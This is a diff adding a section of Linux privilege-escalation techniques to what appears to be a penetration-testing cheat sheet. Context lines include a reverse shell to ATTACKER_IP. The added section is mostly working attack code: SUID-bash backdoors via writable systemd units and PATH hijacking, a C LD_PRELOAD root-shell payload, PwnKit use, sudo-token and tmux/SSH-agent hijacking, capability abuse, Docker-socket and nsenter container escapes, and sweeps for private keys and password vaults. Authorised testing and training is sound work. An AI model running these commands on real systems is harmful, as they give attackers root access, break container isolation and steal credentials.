@@ -215,3 +215,96 @@ script -qc /bin/bash /dev/null
 bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1
 # others: busybox nc / mkfifo / socat / python / perl — see post-exploitation.md
 ```
+
+---
+
+## 14. More escalation vectors
+
+### systemd services & timers
+```bash
+# Writable unit files executed as root
+find /etc/systemd /lib/systemd /run/systemd -name "*.service" -writable 2>/dev/null
+systemctl list-timers --all
+# Edit a writable root service -> add:  ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb'
+systemctl daemon-reload && systemctl restart <unit>
+# A writable service referenced by a root timer = same win.
+```
+
+### PATH hijacking (worked example)
+```bash
+# Root script/binary calls another binary by name (no absolute path) and you control an early PATH dir:
+echo $PATH
+cat > /tmp/evil/service <<'X'
+#!/bin/bash
+cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash
+X
+chmod +x /tmp/evil/service
+export PATH=/tmp/evil:$PATH     # when the root process runs `service`, yours fires
+/tmp/rootbash -p
+```
+
+### LD_PRELOAD / LD_LIBRARY_PATH (sudo env_keep)
+```c
+// shell.c  ->  gcc -fPIC -shared -o /tmp/shell.so shell.c -nostartfiles
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+void _init(){ unsetenv("LD_PRELOAD"); setuid(0); setgid(0); system("/bin/bash -p"); }
+```
+```bash
+sudo -l                                   # look for  env_keep+=LD_PRELOAD
+sudo LD_PRELOAD=/tmp/shell.so <allowed_cmd>
+# Missing-library hijack on a SUID binary:
+ldd /path/suidbin ; # drop a malicious .so where it searches a writable path
+```
+
+### pkexec / Polkit — PwnKit (CVE-2021-4034)
+```bash
+ls -l /usr/bin/pkexec        # SUID & present on almost every distro pre-2022
+./PwnKit                     # or compile the public cve-2021-4034 PoC
+# Polkit CVE-2021-3560 (dbus race) is an alternative on some versions.
+```
+
+### sudo token reuse / caching
+```bash
+sudo -n true 2>/dev/null && echo "cached sudo token present"   # reuse without password
+# If you can ptrace a shell that has a valid token: inject and run sudo (e.g. sudo-inject / nsjail tricks).
+```
+
+### SSH / tmux / screen hijacking
+```bash
+# SSH agent forwarding left open
+SSH_AUTH_SOCK=/tmp/ssh-XXXX/agent.NNN ssh-add -l
+# Attach to another user's root tmux/screen if the socket is accessible
+screen -ls ; screen -x root/<session>
+tmux -S /tmp/tmux-0/default attach
+```
+
+### Capabilities quick wins
+```bash
+getcap -r / 2>/dev/null
+# cap_setuid    -> setuid(0) then shell (python/perl/ruby above)
+# cap_dac_read_search / cap_dac_override -> read any file (shadow) / write any file
+# cap_sys_admin / cap_sys_ptrace -> container escape / inject into root process
+# cap_sys_module -> load a kernel module (insmod a reverse-root module)
+```
+
+### Container escapes (more)
+```bash
+# Privileged container: mount the host disk
+fdisk -l ; mount /dev/sda1 /mnt ; chroot /mnt
+# cgroup release_agent escape (privileged / cap_sys_admin)
+# write a release_agent that runs a payload on the host; see release_agent PoCs
+# Exposed docker socket
+ls -la /var/run/docker.sock && docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh
+# /proc of host mounted, or host PID namespace (nsenter)
+nsenter --target 1 --mount --uts --ipc --net --pid -- bash
+```
+
+### Mail, backups, and juicy files
+```bash
+ls -la /var/mail /var/spool/mail
+find / \( -name "*.bak" -o -name "*.old" -o -name "*~" -o -name "*.save" \) 2>/dev/null
+find / -name "authorized_keys" -o -name "*.kdbx" -o -name "*.ovpn" 2>/dev/null
+grep -RiaE "BEGIN (RSA|OPENSSH|EC) PRIVATE KEY" / 2>/dev/null
+```
